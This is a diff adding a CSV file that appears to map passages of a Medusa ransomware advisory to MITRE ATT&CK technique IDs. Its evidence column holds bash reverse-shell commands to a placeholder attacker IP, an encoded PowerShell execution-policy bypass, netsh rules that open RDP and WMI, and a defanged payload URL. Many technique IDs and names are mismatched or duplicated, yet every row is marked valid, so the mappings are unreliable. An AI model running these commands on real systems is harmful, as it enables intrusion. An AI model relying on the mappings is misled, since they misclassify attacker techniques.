@@ -1,0 +1,17 @@
+technique_id,technique_name,evidence,chunk,valid_id,evidence_found
+T1011.001,Reconnaissance,Medusa is a ransomware-as-a-service (RaaS) variant first identified in June 2021.,0,True,True
+T1059.001,Create Child Process,powershell -exec bypass -enc <base64 encrypted command string>,5,True,True
+T1059.001,Use of native Linux commands to create a reverse TCP,bash -i >& /dev/tcp/<attacker IP>/4444 0>&1,6,True,True
+T1059.002,Use of native Linux commands to create a reverse TCP,bash -i >& /dev/tcp/<attacker IP>/443 0>&1,6,True,True
+T1059.001,Create a new firewall rule,"netsh advfirewall firewall add rule name=""rdp"" dir=in protocol=tcp localport=3389 action=allow",7,True,True
+T1059.002,Create a new firewall rule,"netsh advfirewall firewall set rule group=""windows management instrumentation (wmi)"" new enable=yes",7,True,True
+T1071.001,Use Mimikatz to dump LSASS credentials,"Medusa actors use Mimikatz, the Windows Task Manager, and comsvcs.dll for LSASS dumping to harvest credentials and aid lateral movement.",7,True,True
+T1074.001,Use CrackMapExec to enumerate hosts,"The actors used CrackMapExec (aka NetExec, aka NXC) to enumerate hosts on the network. The information collected included IP address, hostname, operating system (OS) information, and other metadata.",7,True,True
+T1072,Use of Obfuscation,"The actors use Sysinternals PsExec, PDQ Inventory/Deploy, or BigFix [T 1072] to deploy the encryptor, gaze.exe, on files across the network—with the actors disabling Windows Defender and other antivirus services on specific targets.",8,True,True
+T1210,Use of Encryption,"The process gaze.exe terminates all services related to backups, security, databases, communication, file sharing, and websites, and then deletes shadow copies and encrypts files with AES-256 before dropping the ransom note.",8,True,True
+T1059.001,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,True,True
+T1071.001,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,True,True
+T1071.002,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,True,True
+T1071.003,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,True,True
+T1071.004,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,True,True
+T1071.005,Exfiltration Over HTTP,http//45.61.150[.]9 4:8000/storm[.]exe,10,True,True
